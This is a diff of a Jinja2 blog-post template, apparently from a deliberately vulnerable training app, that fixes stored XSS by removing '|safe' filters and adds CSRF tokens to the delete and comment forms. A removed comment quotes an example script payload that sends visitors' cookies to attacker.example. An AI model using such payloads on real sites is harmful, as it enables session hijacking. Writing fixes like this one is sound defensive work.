@@ -12,19 +12,15 @@
                         <span><i class="fa fa-user mr-2"></i>{{ post.author }}</span>
                         <span><i class="fa fa-calendar-alt mr-2"></i>{{ post.created_at[:10] }}</span>
                     </div>
-                    <!-- VULNERABLE (V1-VUL-02a, stored XSS): the |safe filter disables
-                         Jinja2's autoescaping for this one value, so a post body such as
-                         <script>document.location='http://attacker.example/steal?c='+document.cookie</script>
-                         runs in every visitor's browser exactly as written. Fixed in v2
-                         by removing |safe and relying on normal autoescaping. -->
-                    <div class="post-body">{{ post.body|safe }}</div>
+                    <!-- FIXED (V1-VUL-02a, stored XSS): |safe removed; Jinja2 autoescaping turns < > & quotes into entities, so a script tag displays as text. -->
+                    <div class="post-body">{{ post.body }}</div>
 
                     {% if session.get('user_id') == post.author_id %}
                     <div class="d-flex mt-4">
                         <a href="{{ url_for('post_edit', post_id=post.id) }}" class="btn btn-outline-primary mr-3">Edit</a>
-                        <!-- VULNERABLE (V1-VUL-03, CSRF): plain form, no CSRF token.
-                             See post_delete() in app.py for the full exploit explanation. -->
+                        <!-- FIXED (V1-VUL-03, CSRF): the form carries a per-session token checked in app.py. -->
                         <form method="post" action="{{ url_for('post_delete', post_id=post.id) }}">
+<input type="hidden" name="csrf_token" value="{{ csrf_token() }}">
                             <button type="submit" class="btn btn-outline-danger">Delete</button>
                         </form>
                     </div>
@@ -40,9 +36,8 @@
                         </div>
                         <div>
                             <h6 class="mb-1">{{ comment.author }} <small class="text-secondary">{{ comment.created_at[:16] }}</small></h6>
-                            <!-- VULNERABLE (V1-VUL-02b, stored XSS): same |safe mechanism
-                                 as the post body above, applied to comment text. -->
-                            <p class="mb-0">{{ comment.body|safe }}</p>
+                            <!-- FIXED (V1-VUL-02b, stored XSS): |safe removed, same as the post body. -->
+                            <p class="mb-0">{{ comment.body }}</p>
                         </div>
                     </div>
                     {% else %}
@@ -51,6 +46,7 @@
 
                     {% if session.get('username') %}
                     <form method="post" action="{{ url_for('post_comment', post_id=post.id) }}" class="mt-4">
+<input type="hidden" name="csrf_token" value="{{ csrf_token() }}">
                         <div class="form-group">
                             <textarea name="body" class="form-control border-0" rows="3" placeholder="Add a comment..." required></textarea>
                         </div>
